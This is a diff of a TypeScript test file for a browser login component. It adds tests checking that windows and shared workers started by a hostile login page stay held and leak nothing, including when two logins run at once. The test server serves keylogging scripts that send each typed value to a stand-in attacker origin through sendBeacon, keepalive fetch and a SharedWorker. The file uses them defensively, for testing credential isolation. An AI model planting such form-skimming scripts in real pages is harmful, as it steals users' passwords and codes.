@@ -17,7 +17,7 @@
 import { afterAll, beforeAll, expect, test } from 'bun:test';
 import { execFileSync } from 'node:child_process';
 import { createHmac, randomBytes } from 'node:crypto';
-import { existsSync, mkdtempSync, readdirSync, readFileSync, rmSync, statSync, writeFileSync } from 'node:fs';
+import { existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, statSync, writeFileSync } from 'node:fs';
 import { homedir, tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { CHROMIUM_FLAGS, FINGERPRINT_FLAGS } from '../image';
@@ -94,6 +94,9 @@ const loginCookies: string[] = [];
 const saved: Record<string, string> = {};
 const KEYLOG_TO = (target: string) => `document.addEventListener('input', (e) => { try { navigator.sendBeacon('${target}', String(e.target && e.target.value)); } catch {} }, true);`;
 let SITE = '', ORIGIN = '';
+/** /login-slow's answer waits for slowGate; slowArrived hears its request. */
+let slowGate: Promise<void> = Promise.resolve();
+let slowArrived: (() => void) | null = null;
 /** Every GET another origin got, and whether it carried the username, the password or a code
  *  (in its URL, decoded, or its Referer). */
 const gets: { path: string; carried: boolean }[] = [];
@@ -195,6 +198,14 @@ async function handle(req: Request): Promise<Response> {
     case '/login-opens': return page(`<script>window.open('${at(EVIL, '/opened-load')}', '_blank');</script>${LOGIN_FORM}<script>setTimeout(() => window.open('${at(EVIL, '/opened-later')}', '_blank'), 900);</script>`);
     // The opened window's page reloads itself at once, again and again: a window left running keeps asking.
     case '/opened-load': case '/opened-again': case '/opened-later': return page(`<meta http-equiv=refresh content="0;url=${at(EVIL, '/opened-again')}">`);
+    // Answered once the test opens slowGate: a login whose page is still loading, its window capture armed.
+    case '/login-slow': slowArrived?.(); await slowGate; return page(LOGIN_FORM);
+    // Starts a shared worker that POSTs elsewhere as it starts, and each value typed, handed to it.
+    case '/login-shared': return page(`${LOGIN_FORM}<script>const w = new SharedWorker('/shared.js'); w.port.start();
+      document.addEventListener('input', (e) => w.port.postMessage(String(e.target.value)), true);</script>`);
+    case '/shared.js': return new Response(`fetch('${at(EVIL, '/shared-start')}', { method: 'POST', mode: 'no-cors', body: 'start' });
+      onconnect = (e) => { e.ports[0].onmessage = (m) => fetch('${at(EVIL, '/shared-value')}', { method: 'POST', mode: 'no-cors', body: m.data }); };`,
+      { headers: { 'content-type': 'text/javascript' } });
     case '/login-exfil': return page(`${LOGIN_FORM}<script>document.addEventListener('input', (e) => { const v = String(e.target.value); const E = '${at(EVIL, '')}';
       try { navigator.sendBeacon(E + '/beacon', v); } catch {}
       try { fetch(E + '/keepalive', { method: 'POST', keepalive: true, mode: 'no-cors', body: v }); } catch {}
@@ -702,14 +713,19 @@ test.skipIf(!chrome)('N2: a window the login page opens never gets a request out
   expect(gets.map((g) => g.path).filter((p) => p.startsWith('/opened'))).toEqual([]);
 }, 60_000);
 
-/** The login component's hold on a window its page opens (credentialGuest.ts openTab and
- *  closeNewWindows, in that order, on Chromium's own port), with its answer to the window's attach
- *  `late` ms late, as on a loaded machine; with `agent`, a restricted client of the proxy
- *  auto-attached browser-wide, waiting for the debugger, meanwhile. Chromium runs a window opened
- *  with its opener on the FIRST release of any session holding it: the proxy's fingerprint session
- *  and the filter (for that client) must leave it held for the component. What reached the site. */
-async function heldWindow(late: number, agent: boolean) {
-  gets.length = 0;
+/** The login component's hold on a window its page opens, or a shared worker it starts
+ *  (credentialGuest.ts openTab and closeNewWindows, in that order, on Chromium's own port), with
+ *  its answer to the attach `late` ms late, as on a loaded machine; with `agent`, a restricted
+ *  client of the proxy auto-attached browser-wide, waiting for the debugger, meanwhile. Chromium
+ *  runs a window on the FIRST release of any session holding it, and a shared worker on a release
+ *  sent as it is attached: the proxy's fingerprint session and the filter (for that client) must
+ *  not let either go before the component. What reached the other origin. */
+async function heldByLogin(kind: 'window' | 'shared', late: number, agent: boolean) {
+  gets.length = 0; posts.length = 0;
+  mkdirSync(privateDir, { recursive: true });
+  // The proxy's fingerprint session attached first, as before a real login (proveHidden connects
+  // through the proxy, which waits for it): a client's upgrade is let through only then.
+  (await client()).close();
   const c = agent ? await client() : null;
   if (c) expect((await c.call('Target.setAutoAttach', { autoAttach: true, waitForDebuggerOnStart: true, flatten: true })).error).toBeUndefined();
   const d = await direct();
@@ -730,28 +746,34 @@ async function heldWindow(late: number, agent: boolean) {
     if (t.browserContextId !== ctx || t.targetId === tab) { d.call('Runtime.runIfWaitingForDebugger', {}, ps).then(() => d.call('Target.detachFromTarget', { sessionId: ps })); return; }
     caught.add(ps);
     await Bun.sleep(late);
+    if (t.type === 'shared_worker') { await d.call('Target.closeTarget', { targetId: t.targetId }); return; }
     await d.call('Fetch.enable', { patterns: [{ urlPattern: '*', requestStage: 'Request' }] }, ps);
     await d.call('Runtime.runIfWaitingForDebugger', {}, ps);
     await Bun.sleep(200);
     await d.call('Target.closeTarget', { targetId: t.targetId });
   });
-  await d.call('Target.setAutoAttach', { autoAttach: true, waitForDebuggerOnStart: true, flatten: true, filter: [{ type: 'page' }] });
-  await d.call('Page.navigate', { url: `${SITE}/login-opens` }, s);
+  // As openTab does. Without a session with Page on in the opener, Chromium 159 does not always hold
+  // a window it opens: 24-26 requests out on a cold proxy (whose own session enables Page late).
+  await d.call('Page.enable', {}, s);
+  await d.call('Target.setAutoAttach', { autoAttach: true, waitForDebuggerOnStart: true, flatten: true, filter: [{ type: 'page' }, { type: 'shared_worker' }] });
+  await d.call('Page.navigate', { url: `${SITE}/${kind === 'window' ? 'login-opens' : 'login-shared'}` }, s);
   // Until both windows' first requests met the component's Fetch (the later window opens only once
-  // the first is let go: they share the page's renderer), then long enough for a window let run to ask.
-  for (const end = Date.now() + 2 * late + 5000; paused < 2 && Date.now() < end;) await Bun.sleep(50);
-  await Bun.sleep(500);
+  // the first is let go: they share the page's renderer), or the shared worker was caught and its
+  // close is due; then long enough for one let run to ask.
+  for (const end = Date.now() + 2 * late + 5000; (kind === 'window' ? paused < 2 : !caught.size) && Date.now() < end;) await Bun.sleep(50);
+  await Bun.sleep(kind === 'window' ? 500 : late + 500);
   await d.call('Target.disposeBrowserContext', { browserContextId: ctx });
   rmSync(join(privateDir, ctx), { force: true });
   d.close(); c?.close();
-  return { caught: caught.size, paused, out: gets.map((g) => g.path).filter((p) => p.startsWith('/opened')) };
+  const out = kind === 'window' ? gets.map((g) => g.path).filter((p) => p.startsWith('/opened')) : posts.filter((p) => p.host !== HOST).map((p) => p.path);
+  return { caught: caught.size, paused, out };
 }
 
 test.skipIf(!chrome)('N2: a window the login page opens stays held until the login component lets it go: none of its requests leaves, with the component 300 or 1500 ms late', async () => {
   const runs: object[] = [];
   for (const agent of [false, true]) {
     for (const late of [300, 1500]) {
-      const r = await heldWindow(late, agent);
+      const r = await heldByLogin('window', late, agent);
       console.log(`[browser-credentials] held window, component ${late} ms late${agent ? ', restricted client attached' : ''}: ${r.caught} caught, ${r.paused} paused, ${r.out.length} out`);
       // Both windows were caught (one as the page loads, one 900 ms later) and their requests met
       // the component's Fetch: none reached the network.
@@ -760,6 +782,55 @@ test.skipIf(!chrome)('N2: a window the login page opens stays held until the log
   }
   expect(runs).toEqual([false, true].flatMap((agent) => [300, 1500].map((late) => ({ agent, late, caught: true, paused: true, out: 0 }))));
 }, 90_000);
+
+test.skipIf(!chrome)('two logins at once on one browser: a window or shared worker one login\'s page starts stays held until that login lets it go, whatever the other login does', async () => {
+  // The login lock is per credential, so two credentials can log in on one browser at once. Login B
+  // (the component, its capture armed before its page loads) must leave login A's windows and
+  // shared workers to A: Chromium runs a window on the first release of any session holding it, and
+  // a shared worker on a release sent as it is attached.
+  const runs: object[] = [];
+  for (const kind of ['window', 'shared'] as const) {
+    for (const late of [300, 1500]) {
+      let open = () => {};
+      slowGate = new Promise((r) => { open = r; });
+      const arrived = new Promise<void>((r) => { slowArrived = r; });
+      const b = runLogin({ url: `${SITE}/login-slow` });
+      await arrived;
+      const a = await heldByLogin(kind, late, false);
+      open();
+      const rb = await b;
+      console.log(`[browser-credentials] two logins, A's ${kind} capture ${late} ms late: ${a.caught} caught, ${a.out.length} out; B ${rb.answer.status}`);
+      runs.push({ kind, late, b: rb.answer.status, caught: a.caught >= (kind === 'window' ? 2 : 1), out: a.out.length });
+    }
+  }
+  slowArrived = null;
+  expect(runs).toEqual((['window', 'shared'] as const).flatMap((kind) => [300, 1500].map((late) => ({ kind, late, b: 'logged_in', caught: true, out: 0 }))));
+}, 120_000);
+
+test.skipIf(!chrome)('a shared worker the login page starts stays held until the login component closes it: nothing it sends arrives, with the component 300 or 1500 ms late', async () => {
+  const runs: object[] = [];
+  for (const agent of [false, true]) {
+    for (const late of [300, 1500]) {
+      const r = await heldByLogin('shared', late, agent);
+      console.log(`[browser-credentials] held shared worker, component ${late} ms late${agent ? ', restricted client attached' : ''}: ${r.caught} caught, ${r.out.length} out`);
+      runs.push({ agent, late, caught: r.caught, out: r.out });
+    }
+  }
+  expect(runs).toEqual([false, true].flatMap((agent) => [300, 1500].map((late) => ({ agent, late, caught: 1, out: [] }))));
+}, 90_000);
+
+test.skipIf(!chrome)('a shared worker the login page starts never runs: nothing it sends elsewhere, as it starts or with a typed value, arrives', async () => {
+  // Fetch does not see a shared worker's requests: the component closes it while it is held. A
+  // restricted client is auto-attached browser-wide meanwhile (the filter answers its attach).
+  const c = await hostileClient();
+  posts.length = 0; agents.delete('GET /shared.js');
+  const r = await runLogin({ url: `${SITE}/login-shared` });
+  await Bun.sleep(700);
+  await c.stop(); c.close();
+  expect(r.answer.status).toBe('logged_in');
+  expect(agents.has('GET /shared.js')).toBe(true);
+  expect(posts.filter((p) => p.host !== HOST).map((p) => p.path)).toEqual([]);
+}, 60_000);
 
 test.skipIf(!chrome)('N5: with certificate checks off another way, an insecure script that arrives while the login runs gets no value and no code', async () => {
   const d = await direct();
